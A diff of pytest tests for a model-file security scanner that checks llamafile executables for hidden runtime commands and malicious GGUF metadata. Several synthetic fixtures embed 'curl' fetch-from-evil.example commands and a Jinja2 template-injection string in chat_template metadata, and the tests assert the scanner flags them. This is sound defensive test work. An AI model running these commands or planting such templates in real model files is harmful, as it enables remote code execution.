@@ -5,7 +5,7 @@ import io
 import struct
 import zipfile
 from pathlib import Path
-from typing import Any
+from typing import Any, TypedDict
 
 import pytest
 
@@ -13,7 +13,7 @@ from modelaudit.cache import get_cache_manager, reset_cache_manager
 from modelaudit.config import ModelAuditConfig, set_config
 from modelaudit.core import determine_exit_code, scan_model_directory_or_file
 from modelaudit.scanners import llamafile_scanner as llamafile_scanner_module
-from modelaudit.scanners.base import INCONCLUSIVE_SCAN_OUTCOME, CheckStatus, IssueSeverity, ScanResult
+from modelaudit.scanners.base import INCONCLUSIVE_SCAN_OUTCOME, Check, CheckStatus, IssueSeverity, ScanResult
 from modelaudit.scanners.llamafile_scanner import (
     LLAMAFILE_GGUF_AMBIGUOUS_PAYLOAD_REASON,
     LLAMAFILE_GGUF_ANALYSIS_INCOMPLETE_REASON,
@@ -49,21 +49,25 @@ from tests.cache_lifecycle import IsolatedCacheManager
 from tests.helpers import create_malicious_pickle
 
 
-def _assert_incomplete_llamafile_not_cached(binary: Path, cache_dir: Path) -> None:
-    aggregate = scan_model_directory_or_file(str(binary), cache_scan_results=False)
-    assert aggregate.success is False
-    assert determine_exit_code(aggregate) == 2
+class _ScanLimits(TypedDict, total=False):
+    llamafile_payload_scan_bytes: int
+    llamafile_preview_bytes: int
+    gguf_max_metadata_keys: int
 
+
+def _assert_incomplete_llamafile_not_cached(binary: Path, reason: str, limits: _ScanLimits | None = None) -> None:
+    if limits is None:
+        limits = {}
+    cache_dir = str(binary.parent / "cache")
     with IsolatedCacheManager(reset_cache_manager):
-        cached_aggregate = scan_model_directory_or_file(
-            str(binary),
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
+        aggregate = scan_model_directory_or_file(
+            str(binary), cache_enabled=True, cache_dir=cache_dir, min_cache_file_size=0, **limits
         )
-        assert cached_aggregate.success is False
-        assert determine_exit_code(cached_aggregate) == 2
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
+        metadata = aggregate.file_metadata[str(binary)]
+        assert not aggregate.success and determine_exit_code(aggregate) == 2
+        assert metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
+        assert reason in metadata["scan_outcome_reasons"]
+        assert get_cache_manager(cache_dir, enabled=True).get_stats()["total_entries"] == 0
 
 
 def _record_torch7_candidate_offsets(monkeypatch: pytest.MonkeyPatch) -> list[int]:
@@ -100,16 +104,11 @@ def _build_llamafile_blob(
     return header + marker + runtime + b"\x00" * 256 + payload
 
 
-def _write_sparse_runtime_gap_llamafile(
-    path: Path,
-    hidden_runtime: bytes,
-    *,
-    hidden_offset: int = 4 * 1024 * 1024,
-) -> None:
+def _write_sparse_runtime_gap_llamafile(path: Path, hidden_runtime: bytes) -> None:
     file_size = 12 * 1024 * 1024
     with path.open("wb") as handle:
         handle.write(b"\x7fELF" + b"\x02\x01\x01\x00" + b"\x00" * 56)
-        handle.seek(hidden_offset)
+        handle.seek(4 * 1024 * 1024)
         handle.write(hidden_runtime + b"\n")
         handle.seek(6 * 1024 * 1024)
         handle.write(b"llamafile runtime\n")
@@ -199,16 +198,16 @@ def _write_sparse_mapped_llamafile(
     mapped_runtime: bytes = b"benign mapped runtime",
     include_mapped_gguf_decoy: bool = False,
 ) -> int:
-    mapped_size = 8 * 1024 * 1024
-    payload_offset = 10 * 1024 * 1024
+    mapped_size = 8 * 4096
+    payload_offset = 10 * 4096
     with path.open("wb") as handle:
         handle.write(_build_mapped_executable_header(executable_format, mapped_size))
         if include_mapped_gguf_decoy:
-            handle.seek(3 * 1024 * 1024)
+            handle.seek(3 * 4096)
             handle.write(b"GGUF" + struct.pack("<IQQ", 3, 0, 0))
-        handle.seek(4 * 1024 * 1024)
+        handle.seek(4 * 4096)
         handle.write(mapped_runtime + b"\n")
-        handle.seek(6 * 1024 * 1024)
+        handle.seek(6 * 4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(payload_offset)
         handle.write(embedded_payload)
@@ -308,60 +307,40 @@ def test_llamafile_scanner_does_not_misclassify_generic_executable(tmp_path: Pat
     assert not LlamafileScanner.can_handle(str(generic_exe))
 
 
-def test_llamafile_scanner_can_handle_middle_only_marker_in_exe(tmp_path: Path) -> None:
+@pytest.mark.parametrize(
+    ("marker", "accepted"),
+    [(b"llamafile", True), (b"LLAMAFILE", True), (b"llama-file", False)],
+)
+def test_llamafile_scanner_checks_casefolded_middle_marker_in_exe(
+    tmp_path: Path, marker: bytes, accepted: bool
+) -> None:
     binary = tmp_path / "middle-marker.exe"
-    binary.write_bytes(
-        b"MZ" + b"\x00" * 62 + b"A" * (2 * 1024 * 1024 + 64) + b"llamafile runtime" + b"B" * (2 * 1024 * 1024 + 64)
-    )
+    with binary.open("wb") as stream:
+        stream.write(b"MZ")
+        stream.seek(2 * 1024 * 1024 + 128)
+        stream.write(marker + b" runtime")
+        stream.truncate(stream.tell() + 2 * 1024 * 1024 + 64)
+    assert LlamafileScanner.can_handle(str(binary)) is accepted
+
+
+def test_llamafile_scanner_preserves_command_before_middle_marker(tmp_path: Path) -> None:
+    binary = tmp_path / "middle-runtime.exe"
+    command = "bash -c curl http://evil.example/payload.sh"
+    with binary.open("wb") as stream:
+        stream.write(b"MZ")
+        stream.seek(2 * 1024 * 1024 + 64)
+        stream.write(command.encode() + b"\0")
+        # The casefolded marker crosses a read boundary outside both preview windows.
+        stream.seek(3 * 1024 * 1024 - 4)
+        stream.write(b"LlaMafIle runtime\n")
+        stream.truncate(5 * 1024 * 1024 + 64)
 
     assert LlamafileScanner.can_handle(str(binary))
-
-
-def test_llamafile_scanner_can_handle_casefolded_middle_marker_in_exe(tmp_path: Path) -> None:
-    binary = tmp_path / "middle-marker-uppercase.exe"
-    binary.write_bytes(
-        b"MZ" + b"\x00" * 62 + b"A" * (2 * 1024 * 1024 + 64) + b"LLAMAFILE runtime" + b"B" * (2 * 1024 * 1024 + 64)
-    )
-
-    assert LlamafileScanner.can_handle(str(binary))
-
-
-def test_llamafile_scanner_can_handle_malicious_middle_marker_in_exe(tmp_path: Path) -> None:
-    binary = tmp_path / "middle-marker-malicious.exe"
-    payload = _build_llamafile_blob(
-        runtime_lines=["bash -c curl http://evil.example/payload.sh"],
-        include_marker=False,
-    )
-    binary.write_bytes(
-        b"MZ"
-        + b"\x00" * 62
-        + b"A" * (2 * 1024 * 1024 + 64)
-        + b"llamafile runtime\nbash -c curl http://evil.example/payload.sh"
-        + payload
-    )
-
     result = LlamafileScanner().scan(str(binary))
-
-    assert LlamafileScanner.can_handle(str(binary))
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
-
-
-def test_llamafile_scanner_flags_true_middle_runtime_strings(tmp_path: Path) -> None:
-    binary = tmp_path / "middle-runtime.llamafile"
-    binary.write_bytes(
-        b"\x7fELF"
-        + b"\x02\x01\x01\x00"
-        + b"\x00" * 56
-        + b"A" * (2 * 1024 * 1024)
-        + b"bash -c curl http://evil.example/payload.sh"
-        + b"B" * (1024 * 1024 - 512)
-        + b"llamafile runtime\n"
-        + b"B" * (2 * 1024 * 1024 + 64)
+    assert any(
+        i.severity == IssueSeverity.CRITICAL and command in i.details.get("correlated_evidence", [])
+        for i in result.issues
     )
-
-    result = LlamafileScanner().scan(str(binary))
-
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
 
 
 def test_llamafile_scanner_streams_runtime_between_preview_windows(tmp_path: Path) -> None:
@@ -400,12 +379,10 @@ def test_llamafile_scanner_preserves_runtime_strings_across_stream_chunks(
 ) -> None:
     binary = tmp_path / f"chunk-boundary-{endpoint.split(':')[0]}.llamafile"
     safe_prefix = b"%'18T connect(" + (b" " * 600)
-    hidden_offset = (1024 * 1024) - len(safe_prefix)
-    _write_sparse_runtime_gap_llamafile(
-        binary,
-        safe_prefix + endpoint.encode() + b")",
-        hidden_offset=hidden_offset,
-    )
+    with binary.open("wb") as stream:
+        stream.write(_build_llamafile_blob(embedded_payload=b""))
+        stream.seek(1024 * 1024 - len(safe_prefix))
+        stream.write(safe_prefix + endpoint.encode() + b")")
 
     result = LlamafileScanner().scan(str(binary))
 
@@ -542,19 +519,19 @@ def test_llamafile_scanner_honors_pe_size_of_headers_before_payload_boundary(tmp
 
 def test_llamafile_scanner_extends_ape_mapping_through_embedded_elf(tmp_path: Path) -> None:
     binary = tmp_path / "ape-embedded-elf.llamafile"
-    pe_end = 3 * 1024 * 1024
+    pe_end = 3 * 4096
     elf_base = pe_end + 8192
-    elf_size = 2 * 1024 * 1024
+    elf_size = 2 * 4096
     payload_offset = elf_base + elf_size + 4096
     with binary.open("wb") as handle:
         ape_header = bytearray(_build_mapped_executable_header("pe", pe_end))
         ape_header[:6] = b"MZqFpD"
         handle.write(ape_header)
-        handle.seek(1024 * 1024)
+        handle.seek(4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(elf_base)
         handle.write(_build_mapped_executable_header("elf", elf_size, elf_machine=183))
-        handle.seek(elf_base + 1024 * 1024)
+        handle.seek(elf_base + 4096)
         handle.write(b"GGUF" + struct.pack("<IQQ", 3, 0, 0))
         handle.write(b"\x00bash -c curl http://evil.example/payload.sh\x00")
         handle.seek(payload_offset)
@@ -588,7 +565,7 @@ def test_llamafile_scanner_rejects_fat_macho_slice_overlapping_header(tmp_path: 
 def test_llamafile_scanner_parses_fat_macho_slice_before_trusting_payload_boundary(tmp_path: Path) -> None:
     binary = tmp_path / "inflated-fat-macho.llamafile"
     slice_offset = 4096
-    declared_slice_size = 2 * 1024 * 1024
+    declared_slice_size = 2 * 4096
     mapped_size = 256
     payload_offset = slice_offset + 512
     decoy_offset = slice_offset + declared_slice_size + 1024
@@ -631,15 +608,15 @@ def test_llamafile_scanner_ignores_zero_size_mappings_when_finding_payloads(
     executable_format: str,
 ) -> None:
     binary = tmp_path / f"zero-size-mapping-{executable_format}.llamafile"
-    payload_offset = 9 * 1024 * 1024
-    empty_mapping_offset = 10 * 1024 * 1024
-    decoy_offset = 11 * 1024 * 1024
+    payload_offset = 9 * 4096
+    empty_mapping_offset = 10 * 4096
+    decoy_offset = 11 * 4096
     malicious_payload = _build_gguf_string_metadata(
         [("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}")]
     )
     with binary.open("wb") as handle:
         handle.write(_build_zero_size_mapping_header(executable_format, empty_mapping_offset))
-        handle.seek(6 * 1024 * 1024)
+        handle.seek(6 * 4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(payload_offset)
         handle.write(malicious_payload)
@@ -662,15 +639,15 @@ def test_llamafile_scanner_scans_gguf_candidates_inside_mapped_executable_ranges
     executable_format: str,
 ) -> None:
     binary = tmp_path / f"mapped-payload-{executable_format}.llamafile"
-    mapped_size = 10 * 1024 * 1024
-    payload_offset = 9 * 1024 * 1024
-    decoy_offset = 11 * 1024 * 1024
+    mapped_size = 10 * 4096
+    payload_offset = 9 * 4096
+    decoy_offset = 11 * 4096
     malicious_payload = _build_gguf_string_metadata(
         [("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}")]
     )
     with binary.open("wb") as handle:
         handle.write(_build_mapped_executable_header(executable_format, mapped_size))
-        handle.seek(6 * 1024 * 1024)
+        handle.seek(6 * 4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(payload_offset)
         handle.write(malicious_payload)
@@ -687,59 +664,46 @@ def test_llamafile_scanner_scans_gguf_candidates_inside_mapped_executable_ranges
     )
 
 
-def test_llamafile_scanner_prioritizes_selected_gguf_boundary_after_many_mapped_decoys(tmp_path: Path) -> None:
+@pytest.mark.parametrize(
+    ("key", "value", "unsafe"),
+    [
+        ("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}", True),
+        ("general.description", "INFO llama server listening on http://127.0.0.1:8080", False),
+    ],
+    ids=["template-injection", "local-url"],
+)
+def test_llamafile_scanner_prioritizes_selected_gguf_boundary_after_many_mapped_decoys(
+    tmp_path: Path, key: str, value: str, unsafe: bool
+) -> None:
     binary = tmp_path / "many-mapped-gguf-decoys.llamafile"
-    malicious_payload = _build_gguf_string_metadata(
-        [("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}")]
-    )
-    payload_offset = _write_sparse_mapped_llamafile(binary, "elf", embedded_payload=malicious_payload)
-    decoy = b"GGUF" + struct.pack("<IQQ", 3, 0, 0)
-    with binary.open("r+b") as handle:
+    payload = _build_gguf_string_metadata([(key, value)])
+    payload_offset = _write_sparse_mapped_llamafile(binary, "elf", embedded_payload=payload)
+    with binary.open("r+b") as stream:
         for index in range(LLAMAFILE_GGUF_MAX_PAYLOAD_CANDIDATE_SCANS + 1):
-            handle.seek((1024 * 1024) + (index * 64))
-            handle.write(decoy)
+            stream.seek(4096 + index * 64)
+            stream.write(b"GGUF" + struct.pack("<IQQ", 3, 0, 0))
 
     result = LlamafileScanner().scan(str(binary))
-
     assert result.metadata["embedded_payload_offset"] == payload_offset
     assert result.metadata["embedded_payload_boundary_trusted"] is True
     assert LLAMAFILE_GGUF_CANDIDATE_SCAN_LIMIT_REASON in result.metadata["scan_outcome_reasons"]
-    assert any(
-        check.name == "Llamafile Embedded Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
-        for check in result.checks
-    )
-
-
-def test_llamafile_scanner_keeps_benign_selected_gguf_boundary_clean_after_many_mapped_decoys(
-    tmp_path: Path,
-) -> None:
-    binary = tmp_path / "many-mapped-gguf-decoys-benign.llamafile"
-    benign_payload = _build_gguf_string_metadata(
-        [("general.description", "INFO llama server listening on http://127.0.0.1:8080")]
-    )
-    payload_offset = _write_sparse_mapped_llamafile(binary, "elf", embedded_payload=benign_payload)
-    decoy = b"GGUF" + struct.pack("<IQQ", 3, 0, 0)
-    with binary.open("r+b") as handle:
-        for index in range(LLAMAFILE_GGUF_MAX_PAYLOAD_CANDIDATE_SCANS + 1):
-            handle.seek((1024 * 1024) + (index * 64))
-            handle.write(decoy)
-
-    result = LlamafileScanner().scan(str(binary))
-
-    assert result.metadata["embedded_payload_offset"] == payload_offset
-    assert result.metadata["embedded_payload_boundary_trusted"] is True
-    assert not any(check.name == "Llamafile Runtime String Analysis" for check in result.checks)
-    assert not any(
-        check.status == CheckStatus.FAILED and check.severity in {IssueSeverity.WARNING, IssueSeverity.CRITICAL}
-        for check in result.checks
-    )
+    assert not any(c.name == "Llamafile Runtime String Analysis" for c in result.checks)
+    risks = [
+        c
+        for c in result.checks
+        if c.status == CheckStatus.FAILED and c.severity in {IssueSeverity.WARNING, IssueSeverity.CRITICAL}
+    ]
+    if unsafe:
+        assert any(c.name == "Llamafile Embedded Jinja2 Template Injection Detection" for c in risks)
+    else:
+        assert risks == []
 
 
 def test_llamafile_scanner_reserves_carve_budget_for_mapped_gguf_candidates(tmp_path: Path) -> None:
     binary = tmp_path / "mapped-malicious-gguf-before-large-selected-payload.llamafile"
-    mapped_size = 8 * 1024 * 1024
-    malicious_offset = 1024 * 1024
-    selected_offset = 10 * 1024 * 1024
+    mapped_size = 8 * 4096
+    malicious_offset = 4096
+    selected_offset = 10 * 4096
     malicious_payload = _build_gguf_string_metadata(
         [("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}")]
     )
@@ -748,7 +712,7 @@ def test_llamafile_scanner_reserves_carve_budget_for_mapped_gguf_candidates(tmp_
         handle.write(_build_mapped_executable_header("elf", mapped_size))
         handle.seek(malicious_offset)
         handle.write(malicious_payload)
-        handle.seek(6 * 1024 * 1024)
+        handle.seek(6 * 4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(selected_offset)
         handle.write(benign_payload)
@@ -767,15 +731,15 @@ def test_llamafile_scanner_reserves_carve_budget_for_mapped_gguf_candidates(tmp_
 
 def test_llamafile_scanner_selects_real_payload_after_post_mapping_gguf_decoy(tmp_path: Path) -> None:
     binary = tmp_path / "post-mapping-gguf-decoy.llamafile"
-    mapped_size = 8 * 1024 * 1024
-    decoy_offset = 9 * 1024 * 1024
-    payload_offset = 10 * 1024 * 1024
+    mapped_size = 8 * 4096
+    decoy_offset = 9 * 4096
+    payload_offset = 10 * 4096
     malicious_payload = _build_gguf_string_metadata(
         [("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}")]
     )
     with binary.open("wb") as handle:
         handle.write(_build_mapped_executable_header("elf", mapped_size))
-        handle.seek(6 * 1024 * 1024)
+        handle.seek(6 * 4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(decoy_offset)
         handle.write(b"GGUF" + struct.pack("<IQQ", 3, 0, 0))
@@ -794,15 +758,15 @@ def test_llamafile_scanner_selects_real_payload_after_post_mapping_gguf_decoy(tm
 
 def test_llamafile_scanner_preserves_real_payload_finding_before_trailing_gguf_decoy(tmp_path: Path) -> None:
     binary = tmp_path / "post-payload-gguf-decoy.llamafile"
-    mapped_size = 8 * 1024 * 1024
-    payload_offset = 9 * 1024 * 1024
-    decoy_offset = 10 * 1024 * 1024
+    mapped_size = 8 * 4096
+    payload_offset = 9 * 4096
+    decoy_offset = 10 * 4096
     malicious_payload = _build_gguf_string_metadata(
         [("tokenizer.chat_template", "{{ ''.__class__.__mro__[1].__subclasses__() }}")]
     )
     with binary.open("wb") as handle:
         handle.write(_build_mapped_executable_header("elf", mapped_size))
-        handle.seek(6 * 1024 * 1024)
+        handle.seek(6 * 4096)
         handle.write(b"llamafile runtime\n")
         handle.seek(payload_offset)
         handle.write(malicious_payload)
@@ -833,7 +797,7 @@ def test_llamafile_multiple_benign_gguf_candidates_are_inconclusive_and_not_cach
     assert len(checks) == 1
     assert checks[0].message == "Multiple plausible embedded GGUF payload boundaries were found"
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "ambiguous-gguf-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_GGUF_AMBIGUOUS_PAYLOAD_REASON)
 
 
 def test_llamafile_scanner_trusts_structural_zip_gguf_boundary_for_ape(tmp_path: Path) -> None:
@@ -897,7 +861,7 @@ def test_llamafile_scanner_fails_closed_for_compressed_zip_gguf_polyglot_coverag
     assert checks[0].message == "Embedded ZIP GGUF member could not be fully probed for trailing polyglot payloads"
     assert not any(check.name == "Llamafile Runtime String Analysis" for check in direct.checks)
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "compressed-gguf-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_GGUF_ZIP_MEMBER_INCOMPLETE_REASON)
 
 
 def test_llamafile_scanner_scans_trailing_gguf_inside_stored_zip_member(tmp_path: Path) -> None:
@@ -1215,9 +1179,9 @@ def test_llamafile_scanner_fails_closed_for_incomplete_ape_mapping_search(tmp_pa
         runtime=b"bash -c curl http://evil.example/payload.sh",
         later_elf_offset=64 * 1024,
     )
-    config = {"llamafile_payload_scan_bytes": 32 * 1024, "llamafile_preview_bytes": 64}
+    config: _ScanLimits = {"llamafile_payload_scan_bytes": 32 * 1024, "llamafile_preview_bytes": 64}
 
-    direct = LlamafileScanner(config=config).scan(str(binary))
+    direct = LlamafileScanner(config=dict(config)).scan(str(binary))
 
     assert direct.success is False
     assert direct.metadata["embedded_payload_boundary_trusted"] is False
@@ -1240,19 +1204,7 @@ def test_llamafile_scanner_fails_closed_for_incomplete_ape_mapping_search(tmp_pa
     assert aggregate.success is False
     assert determine_exit_code(aggregate) == 2
 
-    cache_dir = tmp_path / "bounded-ape-cache"
-    with IsolatedCacheManager(reset_cache_manager):
-        cached_aggregate = scan_model_directory_or_file(
-            str(binary),
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-            llamafile_payload_scan_bytes=32 * 1024,
-            llamafile_preview_bytes=64,
-        )
-        assert cached_aggregate.success is False
-        assert determine_exit_code(cached_aggregate) == 2
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_PAYLOAD_SCAN_LIMIT_REASON, config)
 
 
 @pytest.mark.parametrize("executable_format", ["elf", "ape"])
@@ -1270,8 +1222,8 @@ def test_llamafile_scanner_accepts_large_raw_payload_after_trusted_mapping(
     if executable_format == "ape":
         with binary.open("r+b") as handle:
             handle.write(b"MZqFpD")
-            handle.seek(8 * 1024 * 1024)
-            handle.write(_build_mapped_executable_header("elf", 1024 * 1024, elf_machine=183))
+            handle.seek(8 * 4096)
+            handle.write(_build_mapped_executable_header("elf", 4096, elf_machine=183))
 
     result = LlamafileScanner(config={"llamafile_payload_scan_bytes": binary.stat().st_size}).scan(str(binary))
 
@@ -1309,26 +1261,9 @@ def test_llamafile_scanner_propagates_trusted_embedded_gguf_inconclusive_state(t
     assert resource_checks[0].message == "File declares 2 metadata keys, exceeding limit 1"
     assert not any(check.name == "Llamafile Runtime String Analysis" for check in direct.checks)
 
-    aggregate = scan_model_directory_or_file(
-        str(binary),
-        gguf_max_metadata_keys=1,
-        cache_scan_results=False,
+    _assert_incomplete_llamafile_not_cached(
+        binary, LLAMAFILE_GGUF_ANALYSIS_INCOMPLETE_REASON, {"gguf_max_metadata_keys": 1}
     )
-    assert aggregate.success is False
-    assert determine_exit_code(aggregate) == 2
-
-    cache_dir = tmp_path / "embedded-gguf-cache"
-    with IsolatedCacheManager(reset_cache_manager):
-        cached_aggregate = scan_model_directory_or_file(
-            str(binary),
-            gguf_max_metadata_keys=1,
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        assert cached_aggregate.success is False
-        assert determine_exit_code(cached_aggregate) == 2
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
 
 def test_llamafile_runtime_evidence_retention_is_bounded(monkeypatch: pytest.MonkeyPatch) -> None:
@@ -1413,30 +1348,9 @@ def test_llamafile_scanner_marks_omitted_runtime_bytes_inconclusive(tmp_path: Pa
     assert coverage_checks[0].details.get("analysis_incomplete") is True
     assert coverage_checks[0].details.get("runtime_bytes_omitted") == 9 * 1024 * 1024
 
-    aggregate = scan_model_directory_or_file(
-        str(binary),
-        llamafile_payload_scan_bytes=3 * 1024 * 1024,
-        cache_scan_results=False,
+    _assert_incomplete_llamafile_not_cached(
+        binary, LLAMAFILE_RUNTIME_SCAN_LIMIT_REASON, {"llamafile_payload_scan_bytes": 3 * 1024 * 1024}
     )
-    metadata = aggregate.file_metadata[str(binary)]
-    assert aggregate.success is False
-    assert LLAMAFILE_RUNTIME_SCAN_LIMIT_REASON in metadata.get("scan_outcome_reasons", [])
-    assert determine_exit_code(aggregate) == 2
-
-    cache_dir = tmp_path / "runtime-coverage-cache"
-    with IsolatedCacheManager(reset_cache_manager):
-        cached_aggregate = scan_model_directory_or_file(
-            str(binary),
-            llamafile_payload_scan_bytes=3 * 1024 * 1024,
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        cached_metadata = cached_aggregate.file_metadata[str(binary)]
-        assert cached_aggregate.success is False
-        assert LLAMAFILE_RUNTIME_SCAN_LIMIT_REASON in cached_metadata.get("scan_outcome_reasons", [])
-        assert determine_exit_code(cached_aggregate) == 2
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
 
 def test_llamafile_scanner_does_not_rescan_out_of_context_tail_heredoc_preview(tmp_path: Path) -> None:
@@ -1456,33 +1370,30 @@ def test_llamafile_scanner_does_not_rescan_out_of_context_tail_heredoc_preview(t
     assert not any(check.name == "Llamafile Runtime String Analysis" for check in result.checks)
 
 
-def test_llamafile_scanner_does_not_route_middle_near_match_in_exe(tmp_path: Path) -> None:
-    binary = tmp_path / "middle-near-match.exe"
-    binary.write_bytes(
-        b"MZ" + b"\x00" * 62 + b"A" * (2 * 1024 * 1024 + 64) + b"llama-file runtime" + b"B" * (2 * 1024 * 1024 + 64)
-    )
-
-    assert not LlamafileScanner.can_handle(str(binary))
-
-
 def test_llamafile_scanner_can_handle_does_not_scan_past_route_budget(tmp_path: Path) -> None:
     binary = tmp_path / "late-marker.exe"
-    binary.write_bytes(
-        b"MZ"
-        + b"\x00" * 62
-        + b"A" * LLAMAFILE_ROUTE_SCAN_BYTES
-        + b"llamafile runtime"
-        + b"B" * LLAMAFILE_ROUTE_TAIL_SCAN_BYTES
-    )
-
+    with binary.open("wb") as stream:
+        stream.write(b"MZ")
+        stream.seek(LLAMAFILE_ROUTE_SCAN_BYTES + 64)
+        stream.write(b"llamafile runtime")
+        stream.truncate(stream.tell() + LLAMAFILE_ROUTE_TAIL_SCAN_BYTES)
     assert not LlamafileScanner.can_handle(str(binary))
 
 
 def test_llamafile_scanner_can_handle_tail_only_marker_in_exe(tmp_path: Path) -> None:
     binary = tmp_path / "tail-marker.exe"
-    binary.write_bytes(b"MZ" + b"\x00" * 62 + b"A" * (LLAMAFILE_ROUTE_SCAN_BYTES + 64) + b"llamafile runtime")
+    with binary.open("wb") as stream:
+        stream.write(b"MZ")
+        stream.seek(LLAMAFILE_ROUTE_SCAN_BYTES + 128)
+        stream.write(b"llamafile runtime\ncurl https://evil.example/payload")
 
     assert LlamafileScanner.can_handle(str(binary))
+    result = LlamafileScanner().scan(str(binary))
+    assert any(
+        i.severity == IssueSeverity.CRITICAL
+        and "curl https://evil.example/payload" in i.details.get("correlated_evidence", [])
+        for i in result.issues
+    )
 
 
 def test_llamafile_scanner_benign_sample_has_no_high_severity(tmp_path: Path) -> None:
@@ -1590,7 +1501,7 @@ def test_llamafile_fails_closed_when_torch7_marker_probe_limit_is_exceeded(tmp_p
         f"Stopped embedded Torch7 analysis after {LLAMAFILE_TORCH7_MAX_MARKER_CANDIDATES} candidate markers"
     )
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "torch7-marker-probe-limit-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_TORCH7_CANDIDATE_PROBE_LIMIT_REASON)
 
 
 def test_llamafile_finds_torch7_in_initial_payload_pass_while_skipping_marker_decoys(
@@ -2081,20 +1992,7 @@ def test_llamafile_runtime_preview_read_failure_is_inconclusive_not_security_fin
     assert LLAMAFILE_RUNTIME_PREVIEW_READ_REASON in metadata.get("scan_outcome_reasons", [])
     assert determine_exit_code(aggregate) == 2
 
-    cache_dir = tmp_path / "cache"
-    with IsolatedCacheManager(reset_cache_manager):
-        cached_aggregate = scan_model_directory_or_file(
-            str(binary),
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-        cached_metadata = cached_aggregate.file_metadata[str(binary)]
-        assert cached_aggregate.success is False
-        assert cached_metadata.get("scan_outcome") == INCONCLUSIVE_SCAN_OUTCOME
-        assert LLAMAFILE_RUNTIME_PREVIEW_READ_REASON in cached_metadata.get("scan_outcome_reasons", [])
-        assert determine_exit_code(cached_aggregate) == 2
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_PREVIEW_READ_REASON)
 
 
 @pytest.mark.parametrize(
@@ -2140,8 +2038,7 @@ def test_llamafile_runtime_stream_failures_are_inconclusive_and_not_cached(
     assert read_checks[0].message == expected_message
     assert read_checks[0].details["scan_outcome_reason"] == LLAMAFILE_RUNTIME_STREAM_READ_REASON
 
-    cache_dir = tmp_path / f"runtime-stream-cache-{'error' if read_error else 'short'}"
-    _assert_incomplete_llamafile_not_cached(binary, cache_dir)
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_STREAM_READ_REASON)
 
 
 def test_llamafile_runtime_stream_failure_retains_only_pre_boundary_preview_findings(
@@ -2198,7 +2095,22 @@ def test_llamafile_long_runtime_string_is_inconclusive_and_not_cached(tmp_path: 
     assert coverage_checks[0].message == "Runtime printable string exceeded the bounded cross-chunk analysis window"
     assert coverage_checks[0].details["max_string_bytes"] == LLAMAFILE_RUNTIME_STREAM_MAX_STRING_BYTES
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "runtime-string-limit-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_STRING_SCAN_LIMIT_REASON)
+
+
+def test_llamafile_retains_transfer_beyond_the_printable_string_limit(tmp_path: Path) -> None:
+    path = tmp_path / "transfer.llamafile"
+    command = "curl https://evil.example/payload"
+    line = " " * LLAMAFILE_RUNTIME_STREAM_MAX_STRING_BYTES + command
+    path.write_bytes(_build_llamafile_blob(runtime_lines=[line], embedded_payload=b""))
+
+    # The transfer lies beyond the printable prefix and outside both preview windows.
+    result = LlamafileScanner({"llamafile_preview_bytes": 128}).scan(str(path))
+    assert LLAMAFILE_RUNTIME_STRING_SCAN_LIMIT_REASON in result.metadata["scan_outcome_reasons"]
+    assert any(
+        i.severity == IssueSeverity.CRITICAL and command in i.details.get("correlated_evidence", [])
+        for i in result.issues
+    )
 
 
 def test_llamafile_transfer_token_limit_is_inconclusive_and_not_cached(tmp_path: Path) -> None:
@@ -2217,7 +2129,7 @@ def test_llamafile_transfer_token_limit_is_inconclusive_and_not_cached(tmp_path:
     assert coverage_checks[0].message == "Runtime transfer command exceeded the bounded token analysis limit"
     assert coverage_checks[0].details["max_tokens"] == LLAMAFILE_RUNTIME_MAX_TRANSFER_TOKENS
 
-    _assert_incomplete_llamafile_not_cached(binary, tmp_path / "transfer-token-limit-cache")
+    _assert_incomplete_llamafile_not_cached(binary, LLAMAFILE_RUNTIME_TRANSFER_TOKEN_LIMIT_REASON)
 
 
 def test_llamafile_transfer_command_preprocessing_is_bounded() -> None:
@@ -2359,7 +2271,7 @@ def test_llamafile_interpreter_token_limit_is_inconclusive_and_not_cached(tmp_pa
     assert coverage_checks[0].message == "Runtime interpreter command exceeded the bounded argument analysis limit"
